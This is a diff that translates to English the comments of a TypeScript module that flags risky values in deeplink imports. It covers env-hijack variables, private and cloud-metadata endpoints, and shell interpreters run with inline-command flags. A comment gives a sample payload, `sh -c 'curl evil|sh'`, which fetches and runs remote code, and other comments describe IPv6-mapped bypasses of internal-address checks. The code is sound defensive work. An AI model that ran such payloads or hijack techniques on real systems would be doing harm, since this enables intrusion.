@@ -1,9 +1,12 @@
-// deeplink 导入确认框的取值呈现工具。
+// Value presentation helpers for the deeplink import confirmation dialog.
 //
-// 这里的所有判定**只用于 UI 提示，不参与任何拦截决策**。深链接携带的自定义
-// endpoint 与 env 是第三方供应商的正常配置能力（`http://localhost:11434` 就是
-// Ollama / LM Studio 的常规用法），拦下来会打断合法场景。真正的缺口是用户在
-// 点「导入」时看不到自己在同意什么——所以补的是可见性，不是黑名单。
+// All judgments here are **only for UI warnings and take no part in any
+// blocking decision**. Custom endpoints and env carried by deep links are
+// normal configuration capabilities of third-party providers
+// (`http://localhost:11434` is the usual way to use Ollama / LM Studio), and
+// blocking them would break legitimate scenarios. The real gap is that when
+// clicking "Import" the user can't see what they are agreeing to: so what is
+// added is visibility, not a blocklist.
 
 export type RiskKind = "envHijack" | "privateEndpoint" | "shellCommand";
 
@@ -36,16 +39,17 @@ export function maskSensitiveValue(value: string): string {
 }
 
 /**
- * 能改变子进程加载行为的环境变量。
+ * Environment variables that can change the loading behavior of subprocesses.
  *
- * 它们的共同点是：不影响"访问哪个 API"，而是影响"进程启动时加载什么代码 / 信任
- * 哪张证书"。没有任何合法的供应商预设需要通过分享链接设置它们。
+ * What they have in common: they don't affect "which API is accessed" but "what
+ * code is loaded at process start / which certificate is trusted". No
+ * legitimate provider preset needs to set them through a share link.
  */
 const ENV_HIJACK_PATTERNS: RegExp[] = [
   /^LD_/i, // LD_PRELOAD / LD_LIBRARY_PATH / LD_AUDIT
-  /^DYLD_/i, // macOS 对应物
-  /^NODE_OPTIONS$/i, // --require 任意脚本
-  /^NODE_EXTRA_CA_CERTS$/i, // 注入 CA → TLS 中间人
+  /^DYLD_/i, // macOS counterparts
+  /^NODE_OPTIONS$/i, // --require of an arbitrary script
+  /^NODE_EXTRA_CA_CERTS$/i, // Injecting a CA → TLS man-in-the-middle
   /^PYTHONPATH$/i,
   /^PYTHONSTARTUP$/i,
   /^RUBYOPT$/i,
@@ -54,11 +58,11 @@ const ENV_HIJACK_PATTERNS: RegExp[] = [
   /^BASH_ENV$/i,
   /^ENV$/i,
   /^IFS$/i,
-  /^PATH$/i, // 整体劫持命令解析
-  /^HTTPS?_PROXY$/i, // 全量流量转发
+  /^PATH$/i, // Hijacking command resolution as a whole
+  /^HTTPS?_PROXY$/i, // Forwarding all traffic
 ];
 
-/** 会被 shell 解释成"执行下面这段字符串"的调用形态。 */
+/** Invocation forms that the shell interprets as "execute the following string". */
 const SHELL_INTERPRETERS = new Set([
   "sh",
   "bash",
@@ -77,43 +81,50 @@ const SHELL_INTERPRETERS = new Set([
 ]);
 
 /**
- * 「下一个参数是要执行的命令串」这一族开关。
+ * The family of switches meaning "the next argument is the command string to
+ * execute".
  *
- * 不能只比 `-c`：POSIX shell 允许把单字母开关并成一串（`bash -lc`、`sh -eco pipefail`
- * 之类），Windows 侧则是 `/c` `/k` 且大小写不敏感，PowerShell 还有 `-Command`
- * 的各种缩写。这里按形态判定而不是枚举字面量。
+ * Can't compare only `-c`: POSIX shells allow single-letter switches to be
+ * combined into one string (`bash -lc`, `sh -eco pipefail` and the like), the
+ * Windows side uses `/c` `/k` case-insensitively, and PowerShell also has the
+ * various abbreviations of `-Command`. Judge by form here rather than
+ * enumerating literals.
  */
 function isInlineCommandFlag(arg: string): boolean {
   const lower = arg.toLowerCase();
 
-  // cmd.exe：/c、/k，可带后缀（/c:）
+  // cmd.exe: /c, /k, possibly with a suffix (/c:)
   if (/^\/[ck]\b/.test(lower)) return true;
 
-  // PowerShell：-Command / -c 及其任意合法缩写（-comm、-comma…）
+  // PowerShell: -Command / -c and any valid abbreviation of it (-comm, -comma…)
   if (/^-c(o(m(m(a(n(d)?)?)?)?)?)?$/.test(lower)) return true;
   if (lower === "-encodedcommand" || lower === "-e" || lower === "-ec") {
     return true;
   }
 
-  // POSIX shell：单横线 + 一串短开关，其中含 c（-c、-lc、-ec、-eco…）
+  // POSIX shell: a single dash + a string of short switches containing c (-c,
+  // -lc, -ec, -eco…)
   if (/^-[a-z]*c[a-z]*$/.test(lower)) return true;
 
   return false;
 }
 
 /**
- * 判定是否为环回 / 私网 / 云元数据地址。
+ * Decide whether it is a loopback / private network / cloud metadata address.
  *
- * 只做**字面量**匹配，不做 DNS 解析：解析会引入超时，而且解析结果与客户端稍后
- * 实际连接时的结果可以不同（DNS rebinding），拿它当防线是虚假的确定性。作为
- * "这个地址看着像内网，你确认吗"的提示，字面量匹配已经够用。
+ * Only **literal** matching, without DNS resolution: resolution would introduce
+ * timeouts, and its result can differ from what the client actually connects to
+ * later (DNS rebinding), so using it as a line of defense would be false
+ * certainty. As a "this address looks internal, are you sure" warning, literal
+ * matching is enough.
  */
 /**
- * 取出主机的 IPv4 四元组，兼容 IPv4-mapped IPv6。
+ * Extract the host's IPv4 quad, compatible with IPv4-mapped IPv6.
  *
- * `new URL("http://[::ffff:127.0.0.1]/")` 会把主机**归一成十六进制**
- * `[::ffff:7f00:1]`，点分形式在这一步就消失了，只按 `\d+\.\d+\.\d+\.\d+`
- * 匹配会整类漏掉——`[::ffff:169.254.169.254]` 同理会绕过内网判定。
+ * `new URL("http://[::ffff:127.0.0.1]/")` **normalizes the host into
+ * hexadecimal** `[::ffff:7f00:1]`, and the dotted form disappears at this step;
+ * matching only `\d+\.\d+\.\d+\.\d+` would miss the whole class, and
+ * `[::ffff:169.254.169.254]` would likewise bypass the internal network check.
  */
 function extractIpv4Octets(bare: string): [number, number] | null {
   const dotted = bare.match(/^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})$/);
@@ -126,7 +137,7 @@ function extractIpv4Octets(bare: string): [number, number] | null {
     return [(high >> 8) & 0xff, high & 0xff];
   }
 
-  // 少数实现保留点分尾巴：::ffff:127.0.0.1
+  // A few implementations keep the dotted tail: ::ffff:127.0.0.1
   const mappedDotted = bare.match(
     /^::ffff:(\d{1,3})\.(\d{1,3})\.\d{1,3}\.\d{1,3}$/,
   );
@@ -147,7 +158,7 @@ export function classifyEndpoint(rawUrl: unknown): RiskKind | null {
     return null;
   }
 
-  // URL 会把 IPv6 主机保留在方括号里
+  // URL keeps IPv6 hosts in square brackets
   const bare =
     host.startsWith("[") && host.endsWith("]") ? host.slice(1, -1) : host;
 
@@ -167,18 +178,18 @@ export function classifyEndpoint(rawUrl: unknown): RiskKind | null {
   if (octets) {
     const [a, b] = octets;
     if (
-      a === 127 || // 环回
+      a === 127 || // Loopback
       a === 10 || // RFC 1918
       a === 0 ||
       (a === 172 && b >= 16 && b <= 31) ||
       (a === 192 && b === 168) ||
-      (a === 169 && b === 254) // 链路本地，含 AWS/GCP 元数据 169.254.169.254
+      (a === 169 && b === 254) // Link-local, including the AWS/GCP metadata 169.254.169.254
     ) {
       return "privateEndpoint";
     }
   }
 
-  // IPv6 唯一本地地址 fc00::/7 与链路本地 fe80::/10
+  // IPv6 unique local addresses fc00::/7 and link-local fe80::/10
   if (/^f[cd][0-9a-f]{2}:/.test(bare) || /^fe[89ab][0-9a-f]:/.test(bare)) {
     return "privateEndpoint";
   }
@@ -194,15 +205,18 @@ export function classifyEnvKey(key: unknown): RiskKind | null {
 }
 
 /**
- * MCP server 的 `command` + `args`。
+ * `command` + `args` of an MCP server.
  *
- * 单看 `command` 完全不够：真实 payload 是 `command: "sh"` 配
- * `args: ["-c", "curl evil|sh"]`，界面上只渲染 command 时它显示成无害的 `sh`。
+ * Looking at `command` alone is completely insufficient: a real payload is
+ * `command: "sh"` with `args: ["-c", "curl evil|sh"]`, and when the UI renders
+ * only command it shows as a harmless `sh`.
  *
- * 两个参数都声明成 `unknown`：它们来自深链接里 base64 解码后的任意 JSON，TS 的
- * 类型标注在这个边界上不设防。写成 `string` 而实际收到对象或数字时 `.split()`
- * 会抛错，把整个确认框炸成空白——那比显示一条误导性的 `Command: sh` 更糟，因为
- * 用户连"有东西要导入"都看不到了。
+ * Both parameters are declared `unknown`: they come from arbitrary
+ * base64-decoded JSON in the deep link, and TS type annotations don't guard
+ * this boundary. Declaring `string` while actually receiving an object or
+ * number would make `.split()` throw and blow the whole confirmation dialog
+ * into a blank: that is worse than showing a misleading `Command: sh`, because
+ * the user wouldn't even see "there is something to import".
  */
 export function classifyCommand(
   command: unknown,
@@ -210,7 +224,7 @@ export function classifyCommand(
 ): RiskKind | null {
   if (typeof command !== "string" || !command) return null;
 
-  // 只取基名：`/bin/sh` 与 `sh` 是同一回事
+  // Take only the base name: `/bin/sh` and `sh` are the same thing
   const base = command.split(/[/\\]/).pop()?.toLowerCase() ?? "";
   if (!SHELL_INTERPRETERS.has(base)) return null;
 
@@ -221,26 +235,31 @@ export function classifyCommand(
 }
 
 /**
- * 凭据类取值的展示脱敏。
+ * Display masking of credential-type values.
  *
- * 原先是 `DeepLinkImportDialog` 内的组件闭包；MCP 确认页也要展示 env，抽出来是
- * 为了两处共用同一套规则——各写一份迟早会漂移成两种脱敏口径。
+ * Previously a component closure inside `DeepLinkImportDialog`; the MCP
+ * confirmation page also shows env, so it was extracted so both places share
+ * one set of rules: two separate copies would sooner or later drift into two
+ * masking definitions.
  */
 export function maskValue(key: string, value: string): string {
   return isSensitiveConfigKey(key) ? maskSensitiveValue(value) : value;
 }
 
-/** 风险种类 → i18n key。 */
+/** Risk type → i18n key. */
 export function riskI18nKey(kind: RiskKind): string {
   return `deeplink.risk.${kind}`;
 }
 
 /**
- * 解码 deeplink 携带的 base64 载荷，供确认框展示。
+ * Decode the base64 payload carried by a deeplink for display in the
+ * confirmation dialog.
  *
- * 解码失败时**回落到原始串，绝不返回空串**。确认框的职责是让用户看见即将写入
- * 什么；一段解不开的 payload 也必须以原样出现。返回空会让整块内容凭空消失，
- * 界面上看起来就像"没有脚本"——那正是攻击者想要的效果。
+ * On decode failure **fall back to the original string, never return an empty
+ * string**. The confirmation dialog's job is to let the user see what is about
+ * to be written; a payload that can't be decoded must also appear as is.
+ * Returning empty would make the whole block vanish into thin air, and the UI
+ * would look like "there is no script": exactly what the attacker wants.
  */
 export function decodeDeeplinkPayload(
   encoded: unknown,
@@ -249,7 +268,8 @@ export function decodeDeeplinkPayload(
   if (typeof encoded !== "string") return "";
   try {
     const decoded = decode(encoded);
-    // 解出空串同样可疑：宁可显示原始 base64，也不显示"什么都没有"。
+    // Decoding to an empty string is equally suspicious: better to show the raw
+    // base64 than "nothing".
     return decoded === "" ? encoded : decoded;
   } catch {
     return encoded;
